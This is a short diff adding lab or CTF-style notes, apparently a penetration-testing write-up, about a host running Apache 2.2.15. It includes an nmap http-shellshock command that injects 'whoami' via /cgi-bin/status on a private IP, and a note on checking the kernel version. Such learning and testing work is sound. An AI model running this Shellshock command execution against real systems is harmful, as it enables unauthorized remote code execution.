@@ -59,5 +59,14 @@ Apache httpd 2.2.15 (CentOS)
 
 ## Part 4
 
+* testing some things
+
+`sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /usr/bin/whoami" 10.0.5.23`
+
+<img width="1029" height="503" alt="image" src="https://github.com/user-attachments/assets/e2a07986-8ba6-4381-a117-481b47564a07" />
+
+* Getting the kernel version
+
+[source](https://www.geeksforgeeks.org/linux-unix/uname-command-in-linux-with-examples/)
 
 ## Part 5
